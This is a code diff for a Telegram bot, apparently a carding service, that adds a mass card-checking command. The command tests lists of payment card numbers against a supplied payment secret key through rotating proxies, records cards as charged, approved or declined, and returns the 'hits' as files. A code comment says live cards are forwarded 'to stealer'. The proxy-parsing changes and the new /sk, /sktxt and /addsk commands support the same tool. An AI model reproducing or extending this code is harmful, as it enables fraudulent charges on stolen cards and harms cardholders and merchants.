+    amount = str(rec.get("amount") or "1.0")
+    _msh_stop_flags[uid] = False
+    stop_kb = _msh_stop_button(uid)
+
+    def _head(idx, total, charged, approved, declined, errors, last_cc, last_resp, icon):
+        pct = int(idx / total * 100) if total else 0
+        safe_cc = html.escape(last_cc)
+        safe_resp = html.escape((last_resp or "")[:120])
+        return (
+            f"{ui_head('𝗠𝗮𝘀𝘀 𝗦𝗸', E_MASS)}\n\n"
+            f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', f'{idx}/{total}{TAB}· {pct}%')}\n"
+            f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', charged)}\n"
+            f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', approved)}\n"
+            f"{ui_kv('𝗗𝗲𝗰𝗹𝗶𝗻𝗲𝗱', declined)}\n"
+            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿𝘀', errors)}\n\n"
+            f"{ui_kv('𝗖𝗮𝗿𝗱', f'<code>{safe_cc}</code>', mono=False)}\n"
+            f"{ui_kv('𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲', f'<code>{safe_resp}</code>', mono=False)} {icon}"
+        )
+
+    async with lock:
+        total = len(cards)
+        status_msg = await message.reply(
+            _head(0, total, 0, 0, 0, 0, "—", "—", E_LOADING),
+            parse_mode="HTML", reply_markup=stop_kb,
+        )
+        # No pre-flight liveness gate: the probe wrongly rejected live keys on a
+        # transport/engine hiccup. A truly dead key just surfaces as ERROR rows
+        # below, which the user sees per-card.
+        charged = approved = declined = errors = 0
+        rows: list[str] = []
+        charged_rows: list[str] = []
+        last_edit = 0.0
+        for i, card in enumerate(cards):
+            if _msh_stop_flags.get(uid):
+                break
+            res = None
+            try:
+                res = await asyncio.wait_for(
+                    _sk_remote_check(card, sk, amount, _proxy_pick(proxies)),
+                    timeout=_SK_HTTP_TIMEOUT + 10,
+                )
+                label, resp = res["status"], res["response"]
+            except asyncio.TimeoutError:
+                label, resp = "ERROR", "Timed out"
+            except Exception as e:
+                label, resp = "ERROR", str(e)[:120] or "Unknown error"
+            icon = E_OK if _sk_hit(label) else (E_FAIL if label == "DECLINED" else E_WARN)
+            line = f"{i + 1}. {card} | {label} | {resp}"
+            rows.append(line)
+            if label == "CHARGED":
+                charged += 1
+                charged_rows.append(line)
+            elif label == "APPROVED":
+                approved += 1
+                charged_rows.append(line)
+            elif label == "DECLINED":
+                declined += 1
+            else:
+                errors += 1
+            # Hit (CHARGED/live): post + pin the card and forward to stealer,
+            # off the loop so flood-waits never stall the sequential run.
+            if _sk_hit(label) and isinstance(res, dict):
+                _spawn_background(_notify_sk_hit(message, card, res, amount))
+                if label == "CHARGED":
+                    _spawn_background(asyncio.to_thread(
+                        record_charge, message.from_user.id,
+                        message.from_user.username, message.from_user.first_name))
+            now = time.monotonic()
+            if (i + 1) == total or now - last_edit >= _PROGRESS_EDIT_INTERVAL:
+                last_edit = now
+                if _claim_progress_edit_slot():
+                    try:
+                        await asyncio.wait_for(status_msg.edit_text(
+                            _head(i + 1, total, charged, approved, declined,
+                                  errors, card, resp, icon),
+                            parse_mode="HTML", reply_markup=stop_kb,
+                        ), timeout=_PROGRESS_EDIT_TIMEOUT)
+                    except Exception:
+                        pass
+
+        stopped = _msh_stop_flags.pop(uid, False)
+        processed = len(rows)
+        pct = int(processed / total * 100) if total else 0
+        uname = (f"@{message.from_user.username}" if message.from_user.username
+                 else html.escape(message.from_user.first_name or "User"))
+        done_icon = E_WARN if stopped else E_OK
+        try:
+            await status_msg.edit_text(
+                f"{ui_head('𝗠𝗔𝗦𝗦 𝗦𝗞 𝗥𝗘𝗦𝗨𝗟𝗧𝗦', done_icon)}\n\n"
+                f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', f'{processed}/{total}{TAB}· {pct}%')}\n"
+                f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', charged)}\n"
+                f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', approved)}\n"
+                f"{ui_kv('𝗗𝗲𝗰𝗹𝗶𝗻𝗲𝗱', declined)}\n"
+                f"{ui_kv('𝗘𝗿𝗿𝗼𝗿𝘀', errors)}\n"
+                f"\n{ui_kv('𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗯𝘆', uname, mono=False, emoji=E_SPARKLE)}",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+
+        async def _send_file(title: str, icon: str, fname: str, lines: list[str]) -> None:
+            if not lines:
+                return
+            note = "Note: stopped by user.\n" if stopped else ""
+            if truncated:
+                note += f"Note: input exceeded limit, only first {mass_limit} cards processed.\n"
+            body = (f"Mass Sk Results\n{title}\nProcessed: {processed}/{total}\n"
+                    f"Count: {len(lines)}\n" + note + "\n" + "\n".join(lines))
+            bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
+            bio.name = f"@KamalXD_Bot_{fname}.txt"
+            try:
+                await message.reply_document(
+                    types.InputFile(bio),
+                    caption=f"{ui_head(title, icon)}\n\n<b>Cards</b> : <code>{len(lines)}</code>",
+                    parse_mode="HTML",
+                )
+            except Exception:
+                logger.exception("sktxt: failed to send %s file", fname)
+
+        await _send_file("Sk Hits", E_MSH_CHARGED, "sk_hits", charged_rows)
+        await _send_file("All Sk Results", E_MSH_FULL, "sk_all", rows)
+
 
 # ── Feedback (/f) ─────────────────────────────────────────────────────────
 
@@ -4941,14 +6096,18 @@ async def _sys_proxy_add_bulk(message: types.Message, raw_text: str):
             f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
             f'{ui_note("No valid proxies found")}\n\n'
             f'{ui_cmd("host:port", "no auth")}\n'
-            f'{ui_cmd("host:port:user:pass", "with auth")}',
+            f'{ui_cmd("host:port:user:pass", "with auth")}\n'
+            f'{ui_cmd("http://host:port:user:pass", "scheme + auth")}\n'
+            f'{ui_cmd("http://user:pass@host:port", "URL auth")}',
             parse_mode="HTML",
         )
         return
     added = []
+    existing = {_canonical_proxy(p) or p.strip() for p in current}
     for p in proxy_list:
-        if p not in current:
+        if p not in existing:
             current.append(p)
+            existing.add(p)
             added.append(p)
     await asyncio.to_thread(_set_system_proxies, current)
     await message.reply(
@@ -4992,7 +6151,7 @@ async def sys_proxy_handler(message: types.Message):
         await message.reply(
             f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_BOLT)}\n\n'
             f'{plist}\n\n'
-            f'{ui_cmd("/sys_proxy add host:port:user:pass", "add one")}\n'
+            f'{ui_cmd("/sys_proxy add host:port[:user:pass] or URL", "add one")}\n'
             f'{ui_cmd("/sys_proxy add", "paste multiple lines")}\n'
             f'{ui_cmd("/sys_proxy", "reply to a .txt file")}\n'
             f'{ui_cmd("/sys_proxy remove 1", "remove by index")}\n'
@@ -5037,7 +6196,7 @@ async def sys_proxy_handler(message: types.Message):
     else:
         await message.reply(
             f'{ui_head("𝗦𝗬𝗦𝗧𝗘𝗠 𝗣𝗥𝗢𝗫𝗬", E_WARN)}\n\n'
-            f'{ui_cmd("/sys_proxy add host:port:user:pass", "add one")}\n'
+            f'{ui_cmd("/sys_proxy add host:port[:user:pass] or URL", "add one")}\n'
             f'{ui_cmd("/sys_proxy add", "paste multiple lines")}\n'
             f'{ui_cmd("/sys_proxy", "reply to a .txt file")}\n'
             f'{ui_cmd("/sys_proxy remove 1", "remove by index")}\n'
@@ -5504,9 +6663,9 @@ async def _proxy_text(uid: int) -> str:
     proxies = await asyncio.to_thread(get_user_proxies, uid)
     text = (
         f'{ui_head("𝗣𝗥𝗢𝗫𝗬", E_GEAR)}\n\n'
-        f'{ui_cmd("/setproxy host:port:user:pass", "add proxy")}\n'
+        f'{ui_cmd("/setproxy host:port[:user:pass] or URL", "add proxy")}\n'
         f'{ui_cmd("/chkproxy", "check + remove dead")}\n'
-        f'{ui_cmd("/rmproxy host:port:user:pass", "remove proxy")}\n'
+        f'{ui_cmd("/rmproxy host:port[:user:pass] or URL", "remove proxy")}\n'
         f'{ui_cmd("/rmproxy all", "remove all")}'
     )
     if not proxies:
@@ -5535,15 +6694,17 @@ async def proxy_handler(message: types.Message):
     )
 
 async def setproxy_handler(message: types.Message):
-    """/setproxy host:port[:user:pass] — one-shot add, no menu round-trip."""
+    """/setproxy — one-shot add. Accepts host:port[:user:pass] and proxy URLs."""
     if not await _require_plan(message):
         return
     parts = (message.text or "").split(maxsplit=1)
     if len(parts) < 2 or not parts[1].strip():
         await message.reply(
             f'{ui_head("𝗦𝗘𝗧 𝗣𝗥𝗢𝗫𝗬", E_BOLT)}\n\n'
-            f'{ui_cmd("/setproxy host:port", "no auth")}\n'
-            f'{ui_cmd("/setproxy host:port:user:pass", "with auth")}\n\n'
+            f'{ui_cmd("host:port", "no auth")}\n'
+            f'{ui_cmd("host:port:user:pass", "with auth")}\n'
+            f'{ui_cmd("http://host:port:user:pass", "scheme + auth")}\n'
+            f'{ui_cmd("http://user:pass@host:port", "URL auth")}\n\n'
             f'{ui_note("One per line to add several at once")}',
             parse_mode="HTML",
         )
@@ -5551,15 +6712,17 @@ async def setproxy_handler(message: types.Message):
     await _add_proxies_bulk(message, parts[1])
 
 def _parse_proxy_lines(text: str) -> list[str]:
-    proxies = []
+    """Canonicalise every valid proxy line. Accepts all shapes in
+    _parse_proxy_parts() and silently skips comments / junk."""
+    proxies: list[str] = []
     for line in text.splitlines():
         line = line.strip()
         if not line or line.startswith("#"):
             continue
-        parts = line.split(":")
-        if len(parts) in (2, 4):
-            proxies.append(line)
-    return proxies
+        canon = _canonical_proxy(line)
+        if canon:
+            proxies.append(canon)
+    return list(dict.fromkeys(proxies))
 
 _pxy_check_inflight: set[int] = set()
 
@@ -5575,7 +6738,7 @@ async def _check_user_proxies(uid: int, status_msg: types.Message) -> None:
             await status_msg.edit_text(
                 f'{ui_head("𝗖𝗛𝗘𝗖𝗞 𝗣𝗥𝗢𝗫𝗬", E_GEAR)}\n\n'
                 f'{ui_note("No proxies to check")}\n\n'
-                f'{ui_cmd("/setproxy host:port:user:pass", "add one")}',
+                f'{ui_cmd("/setproxy host:port[:user:pass] or URL", "add one")}',
                 parse_mode="HTML",
             )
         except Exception:
@@ -5678,7 +6841,7 @@ async def chkproxy_handler(message: types.Message):
         await message.reply(
             f'{ui_head("𝗖𝗛𝗘𝗖𝗞 𝗣𝗥𝗢𝗫𝗬", E_GEAR)}\n\n'
             f'{ui_note("No proxies to check")}\n\n'
-            f'{ui_cmd("/setproxy host:port:user:pass", "add one")}',
+            f'{ui_cmd("/setproxy host:port[:user:pass] or URL", "add one")}',
             parse_mode="HTML",
         )
         return
@@ -5702,7 +6865,9 @@ async def _add_proxies_bulk(message: types.Message, raw_text: str):
             f'{ui_head("𝗔𝗗𝗗 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
             f'{ui_note("No valid proxies found")}\n\n'
             f'{ui_cmd("host:port", "no auth")}\n'
-            f'{ui_cmd("host:port:user:pass", "with auth")}',
+            f'{ui_cmd("host:port:user:pass", "with auth")}\n'
+            f'{ui_cmd("http://host:port:user:pass", "scheme + auth")}\n'
+            f'{ui_cmd("http://user:pass@host:port", "URL auth")}',
             parse_mode="HTML",
         )
         return
@@ -5799,7 +6964,7 @@ async def _add_proxies_bulk(message: types.Message, raw_text: str):
     )
 
 async def rmproxy_handler(message: types.Message):
-    """/rmproxy host:port[:user:pass] | /rmproxy all — drop saved proxies."""
+    """/rmproxy <proxy> | /rmproxy all — drop saved proxies (any input format)."""
     if not await _require_plan(message):
         return
     uid = message.from_user.id
@@ -5810,6 +6975,7 @@ async def rmproxy_handler(message: types.Message):
             f'{ui_head("𝗥𝗘𝗠𝗢𝗩𝗘 𝗣𝗥𝗢𝗫𝗬", E_BOLT)}\n\n'
             f'{ui_cmd("/rmproxy host:port", "no auth")}\n'
             f'{ui_cmd("/rmproxy host:port:user:pass", "with auth")}\n'
+            f'{ui_cmd("/rmproxy http://host:port:user:pass", "scheme + auth")}\n'
             f'{ui_cmd("/rmproxy all", "clear the list")}\n\n'
             f'{ui_note("One per line to remove several at once")}',
             parse_mode="HTML",
@@ -5831,14 +6997,20 @@ async def rmproxy_handler(message: types.Message):
             f'{ui_head("𝗥𝗘𝗠𝗢𝗩𝗘 𝗣𝗥𝗢𝗫𝗬", E_FAIL)}\n\n'
             f'{ui_note("No valid proxies found")}\n\n'
             f'{ui_cmd("host:port", "no auth")}\n'
-            f'{ui_cmd("host:port:user:pass", "with auth")}',
+            f'{ui_cmd("host:port:user:pass", "with auth")}\n'
+            f'{ui_cmd("http://host:port:user:pass", "scheme + auth")}\n'
+            f'{ui_cmd("http://user:pass@host:port", "URL auth")}',
             parse_mode="HTML",
         )
         return
 
-    saved = set(await asyncio.to_thread(get_user_proxies, uid))
-    found = [p for p in wanted if p in saved]
-    missing = [p for p in wanted if p not in saved]
+    saved = await asyncio.to_thread(get_user_proxies, uid)
+    saved_by_canon = {}
+    for p in saved:
+        key = _canonical_proxy(p) or p.strip()
+        saved_by_canon.setdefault(key, p)
+    found = [saved_by_canon[p] for p in wanted if p in saved_by_canon]
+    missing = [p for p in wanted if p not in saved_by_canon]
 
     if found:
         def _drop() -> None:
@@ -6519,6 +7691,9 @@ dp.register_message_handler(import_handler, commands=["import"])
 dp.register_message_handler(spoiler_handler, commands=["spoiler"])
 dp.register_message_handler(sh_handler, commands=["sh"])
 dp.register_message_handler(msh_handler, commands=["msh"])
+dp.register_message_handler(addsk_handler, commands=["addsk"])
+dp.register_message_handler(sk_handler, commands=["sk"])
+dp.register_message_handler(sktxt_handler, commands=["sktxt"])
 dp.register_message_handler(clean_handler, commands=["clean"])
 dp.register_message_handler(split_handler, commands=["split"])
 dp.register_message_handler(fbin_handler, commands=["fbin"])
